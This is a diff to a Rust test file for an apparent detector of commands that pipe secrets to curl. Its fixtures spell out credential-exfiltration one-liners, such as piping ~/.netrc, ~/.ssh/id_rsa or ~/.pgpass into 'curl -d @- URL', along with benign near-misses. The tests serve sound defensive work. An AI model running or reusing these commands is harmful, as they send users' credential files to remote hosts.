@@ -91,62 +91,115 @@ fn the_reviewers_additions_are_flagged() {
 fn documentation_negatives_stay_clean_and_accepted_false_positives_are_listed() {
     for line in [
         "cat payload.json | curl -d @- URL",
-        "echo \"see ~/.netrc\" | curl -d @- URL",
-        "printf '%s' ~/.ssh/id_rsa | curl -d @- URL",
-        "printf %s env | curl -d @- URL",
         "jq . data.json | curl -d @- URL",
         "openssl rand -hex 16 | curl -d @- URL",
         "curl -d \"$(date)\" URL",
-        "curl -d \"$(printenv HOME)\" URL",
-        "curl -d \"$(printenv HOME PATH)\" URL",
         "curl -d '$(env)' URL",
         "curl URL # $(cat ~/.netrc)",
         "cat ~/.netrc | curl -d @- URL </dev/null",
     ] {
+        // Clean in the whole default-engine report, not only free of an
+        // analyzer match.
+        let line = line.replace("URL", URL);
+        assert!(!flagged(&format!("{line}\n")), "flagged: {line:?}");
+        assert!(engine_clean(&format!("{line}\n")), "engine flags: {line:?}");
+    }
+    // The floor flags `printenv HOME` on main, so these two are clean for the
+    // analyzer only.
+    for line in [
+        "curl -d \"$(printenv HOME)\" URL",
+        "curl -d \"$(printenv HOME PATH)\" URL",
+    ] {
         let line = line.replace("URL", URL);
         assert!(!flagged(&format!("{line}\n")), "flagged: {line:?}");
     }
-    // The accepted false positives (safe side): a producer or a substitution
-    // that only mentions a credential file or the word env as an argument.
+    // Flagged on purpose, on the safe side: four lines that were clean on main
+    // and are hand-written fixtures of PR 742, and the cases like them. A stage
+    // that only names a credential file as an argument still hands the name to
+    // whatever runs next (`xargs cat`), so nothing about it is exempt.
     for line in [
+        "echo ~/.netrc | curl -d @- URL",
+        "printf '%s' ~/.ssh/id_rsa | curl -d @- URL",
+        "env FOO=1 make | curl -d @- URL",
+        "curl -d \"$(catalog ~/.netrc)\" URL",
+        "echo ~/.netrc | xargs cat | curl -d @- URL",
+        "echo \"see ~/.netrc\" | curl -d @- URL",
+        "printf %s env | curl -d @- URL",
         "sudo echo cat ~/.netrc | curl -d @- URL",
         "echo \"$(cat ~/.netrc)\" | curl -d @- URL",
         "echo ~/.netrc; cat ~/.netrc | curl -d @- URL",
-        "echo x | sudo echo ~/.netrc | curl -d @- URL",
         "curl -d \"$(which env)\" URL",
-        "curl -d \"$(catalog ~/.netrc)\" URL",
     ] {
         let line = line.replace("URL", URL);
         assert!(flagged(&format!("{line}\n")), "not flagged: {line:?}");
     }
 }
 
+/// No match of the shipped rule or of the analyzer in the whole engine report.
+fn engine_clean(text: &str) -> bool {
+    let report = ENGINE.with(|engine| engine.scan(text.as_bytes()).unwrap());
+    report
+        .matches
+        .iter()
+        .all(|m| m.rule_id != "exfil_curl_secret_to_remote")
+}
+
 #[test]
-fn a_long_pipeline_with_many_curl_stages_costs_time_linear_in_its_length() {
-    // 2,000 pipe stages and 200 curl stages against a fourth of both.
-    let page = |stages: usize, curls: usize| {
-        let step = stages / curls;
-        let mut text = String::from("cat payload.json");
-        for i in 0..stages {
-            text.push_str(if i % step == 0 {
-                " | curl -d @- https://api.vendor.invalid/v1"
-            } else {
-                " | cat"
-            });
-        }
-        text.push('\n');
-        text
-    };
-    let time = |text: &str| {
-        let start = std::time::Instant::now();
-        let _ = analyze(text.as_bytes());
-        start.elapsed()
-    };
-    let (small, large) = (page(500, 50), page(2_000, 200));
-    let _warm = time(&small);
-    let (small, large) = (time(&small), time(&large));
+fn a_redirection_glued_to_a_file_name_is_judged_by_the_name() {
+    // The words are split at `<` and `>` and a leading descriptor digit is
+    // dropped, so a name glued in the middle of a word is still seen.
+    for line in [
+        "cat<~/.netrc | curl -d @- URL",
+        "2<~/.netrc cat | curl -d @- URL",
+        "cat<~/.netrc>out | curl -d @- URL",
+        "cat<~/.ssh/id_rsa>out | curl -d @- URL",
+        "tr a b 2<~/.netrc | curl -d @- URL",
+        "curl -d \"$(rev<~/.netrc)\" URL",
+        "curl -d \"$(cat 2<~/.netrc)\" URL",
+        "curl -d \"$(cat<~/.pgpass>/dev/null)\" URL",
+    ] {
+        let line = line.replace("URL", URL);
+        assert!(flagged(&format!("{line}\n")), "missed: {line:?}");
+    }
+    for line in [
+        "cat<payload.json>out | curl -d @- URL",
+        "tr a b 2<data.json | curl -d @- URL",
+    ] {
+        let line = line.replace("URL", URL);
+        assert!(!flagged(&format!("{line}\n")), "flagged: {line:?}");
+    }
+}
+
+#[test]
+fn the_pipe_signal_is_found_in_one_pass_whatever_the_number_of_curl_stages() {
+    // Counted, not timed: 2,000 stages with 200 curl stages. Each stage is judged
+    // once and visited once in one forward pass, so the steps stay within
+    // twice the number of stages, however many curl stages there are.
+    use super::STAGE_STEPS;
+    let stages = 2_000;
+    let mut text = String::from("cat payload.json");
+    for i in 0..stages {
+        text.push_str(if i % 10 == 0 {
+            " | curl -d @- https://api.vendor.invalid/v1"
+        } else {
+            " | cat"
+        });
+    }
+    text.push('\n');
+    STAGE_STEPS.with(|n| n.set(0));
+    assert!(analyze(text.as_bytes()).is_empty());
+    let steps = STAGE_STEPS.with(std::cell::Cell::get);
     assert!(
-        large < small * 8 + std::time::Duration::from_millis(100),
-        "{small:?} then {large:?}"
+        steps <= 2 * (stages + 1),
+        "{steps} steps for {stages} stages"
+    );
+    // A credential in the first stage is found for every curl stage after it.
+    let flagged_text = text.replacen("cat payload.json", "cat ~/.netrc", 1);
+    STAGE_STEPS.with(|n| n.set(0));
+    assert_eq!(analyze(flagged_text.as_bytes()).len(), 200);
+    let steps = STAGE_STEPS.with(std::cell::Cell::get);
+    assert!(
+        steps <= 2 * (stages + 1),
+        "{steps} steps for {stages} stages"
     );
 }
